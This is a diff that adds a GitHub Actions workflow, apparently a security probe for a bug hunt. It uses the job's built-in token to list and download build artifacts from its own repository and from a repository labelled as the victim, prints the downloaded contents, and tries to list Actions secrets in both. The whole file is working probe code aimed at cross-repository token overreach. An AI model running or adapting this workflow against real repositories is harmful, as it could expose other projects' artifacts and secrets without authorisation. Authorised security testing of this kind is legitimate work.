@@ -1,0 +1,51 @@
+name: a7-hunt3
+on:
+  workflow_dispatch:
+permissions:
+  actions: read
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Cross-repo artifact access with GITHUB_TOKEN
+        env:
+          GH_TOKEN: ${{ github.token }}
+          SELF_REPO: mr-hrydarie/ghhunt-a7-1798393668
+          VICTIM_REPO: mr-hrydarie/ghhunt-a7-victim-1798393668
+        run: |
+          set +e
+          dl() {
+            local url="$1" out="$2"
+            code=$(curl -sS -D /tmp/hdr.txt -o /dev/null -w "%{http_code}" -H "Authorization: Bearer $GH_TOKEN" "$url")
+            echo "API_HTTP_STATUS=$code"
+            loc=$(grep -i '^location:' /tmp/hdr.txt | head -1 | sed 's/^location: //' | tr -d '\r')
+            echo "REDIRECT_HOST=$(echo "$loc" | sed -E 's#^(https?://[^/]+).*#\1#')"
+            if [ -n "$loc" ]; then
+              code2=$(curl -sS -o "$out" -w "%{http_code}" "$loc")
+              echo "BLOB_HTTP_STATUS=$code2"
+            fi
+          }
+          echo "A7_EPOCH=1798393668"
+          echo "=== self repo artifacts list with GH_TOKEN (actions: read) ==="
+          code=$(curl -sS -o /tmp/selfart.json -w "%{http_code}" -H "Authorization: Bearer $GH_TOKEN" "https://api.github.com/repos/$SELF_REPO/actions/artifacts?per_page=3")
+          echo "HTTP_STATUS=$code"
+          head -c 500 /tmp/selfart.json; echo
+          echo "=== self repo artifact 17990747925 zip download with GH_TOKEN ==="
+          dl "https://api.github.com/repos/$SELF_REPO/actions/artifacts/17990747925/zip" /tmp/selfart.zip
+          python3 -c "import zipfile;z=zipfile.ZipFile('/tmp/selfart.zip');print(z.namelist());print(z.read(z.namelist()[0]).decode())" 2>&1 | head -20
+          echo "=== victim repo artifacts list with GH_TOKEN ==="
+          code=$(curl -sS -o /tmp/victimart.json -w "%{http_code}" -H "Authorization: Bearer $GH_TOKEN" "https://api.github.com/repos/$VICTIM_REPO/actions/artifacts?per_page=3")
+          echo "HTTP_STATUS=$code"
+          cat /tmp/victimart.json; echo
+          echo "=== victim repo artifact 17991432910 zip download with GH_TOKEN ==="
+          dl "https://api.github.com/repos/$VICTIM_REPO/actions/artifacts/17991432910/zip" /tmp/victimart.zip
+          head -c 500 /tmp/victimart.zip; echo
+          echo "=== self repo secrets list with GH_TOKEN (actions: read) ==="
+          code=$(curl -sS -o /tmp/secrets.json -w "%{http_code}" -H "Authorization: Bearer $GH_TOKEN" "https://api.github.com/repos/$SELF_REPO/actions/secrets")
+          echo "HTTP_STATUS=$code"
+          cat /tmp/secrets.json; echo
+          echo "=== victim repo secrets list with GH_TOKEN ==="
+          code=$(curl -sS -o /tmp/vsecrets.json -w "%{http_code}" -H "Authorization: Bearer $GH_TOKEN" "https://api.github.com/repos/$VICTIM_REPO/actions/secrets")
+          echo "HTTP_STATUS=$code"
+          cat /tmp/vsecrets.json; echo
